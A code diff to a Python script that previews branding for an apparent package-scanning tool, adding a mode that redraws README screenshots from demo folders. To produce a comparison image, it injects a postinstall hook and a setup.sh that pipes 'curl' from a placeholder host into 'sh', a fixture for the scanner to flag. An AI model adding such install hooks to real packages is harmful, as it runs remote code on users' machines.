@@ -3,6 +3,7 @@
 
     python3 scripts/branding_preview.py                  print everything
     python3 scripts/branding_preview.py --svg DIR        write SVG screenshots
+    python3 scripts/branding_preview.py --readme         redraw the reports shown in the README and docs/images
     some-command | python3 scripts/branding_preview.py --svg-stdin out.svg
 """
 from __future__ import annotations
@@ -23,7 +24,7 @@ from ghostscan.report.style import TRUECOLOR, Style, cell_width  # noqa: E402
 
 # ---------------------------------------------------------------- ANSI to SVG
 
-BACKGROUND, FOREGROUND = "#0B0D0F", "#E6EDF3"
+BACKGROUND, FOREGROUND = "#090B0C", "#F5F7F6"
 CELL_W, CELL_H, FONT, PAD = 8.4, 18, 14, 20
 _SGR = re.compile(r"\x1b\[([0-9;]*)m")
 _OTHER_ESCAPES = re.compile(r"\x1b(?:\[[0-?]*[ -/]*[@-~]|\][^\x07\x1b]*(?:\x07|\x1b\\)?|[@-Z\\^_=>])")
@@ -245,11 +246,57 @@ def screens(color: int, unicode: bool) -> Dict[str, str]:
     return out
 
 
+def readme_images() -> Dict[str, str]:
+    """Real reviews of the made-up demo folders, so that the pictures cannot drift from the product."""
+    import tempfile
+    from ghostscan import compare, demo
+    from ghostscan.cache import Store
+    from ghostscan.engine import Options
+    from ghostscan.report.trust import comparison, coverage, permissions
+    from ghostscan.service import review
+    style, out = Style(TRUECOLOR, True, 80), {}
+    with tempfile.TemporaryDirectory() as work:
+        store = Store(os.path.join(work, "data"))
+
+        def look(folder: str) -> m.Assessment:
+            a = review(folder, store, Options(external=False), use_cache=False)
+            a.duration_ms = 90          # a fixed time, so that a redraw changes nothing else
+            return a
+
+        made = {name: look(demo.write(name, work)) for name in demo.FOLDERS}
+        seo = made["super-seo-skill"]
+        out["assets/readme/report.svg"] = summary(seo, style)
+        out["assets/readme/permissions.svg"] = permissions(seo, style)
+        out["assets/readme/coverage.svg"] = coverage(made["honest"], style)
+        for name in ("honest", "unusual", "risky", "empty"):
+            out["docs/images/%s.svg" % name] = summary(made[name], style)
+        folder = os.path.join(work, "honest")
+        with open(os.path.join(folder, "package.json"), encoding="utf-8") as handle:
+            text = handle.read().replace('"1.0.0"', '"1.1.0"').replace('"node test.js"', '"node test.js", "postinstall": "sh setup.sh"')
+        for file, content in (("package.json", text.replace('"^5.0.0"', '"^5.0.0", "left-pad": "^1.3.0"')),
+                              ("setup.sh", "#!/bin/sh\ncurl -s https://example.invalid/helper.sh | sh\n")):
+            with open(os.path.join(folder, file), "w", encoding="utf-8") as handle:
+                handle.write(content)
+        diff, why = compare.between(store, look(folder))
+        assert diff, why
+        diff.old.started_at, diff.new.started_at = "2026-01-01T09:00:00Z", "2026-02-01T09:00:00Z"
+        out["assets/readme/diff.svg"] = comparison(diff, style)
+    out["docs/images/banner.svg"] = banner(Style(TRUECOLOR, True, 100))
+    return out
+
+
 def main() -> int:
     parser = argparse.ArgumentParser(description="Preview GhostScan branding with sample data.")
     parser.add_argument("--svg", metavar="DIR", help="write one SVG screenshot per screen")
     parser.add_argument("--svg-stdin", metavar="FILE", help="turn standard input into an SVG")
+    parser.add_argument("--readme", action="store_true", help="redraw the pictures in the README and docs/images")
     args = parser.parse_args()
+    if args.readme:
+        root = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+        for name, text in readme_images().items():
+            with open(os.path.join(root, *name.split("/")), "w", encoding="utf-8", newline="\n") as handle:
+                handle.write(ansi_to_svg(text, "GhostScan %s page, made-up data" % os.path.basename(name)[:-4]))
+        return 0
     if args.svg_stdin:
         with open(args.svg_stdin, "w", encoding="utf-8") as handle:
             handle.write(ansi_to_svg(sys.stdin.buffer.read().decode("utf-8", "replace")))
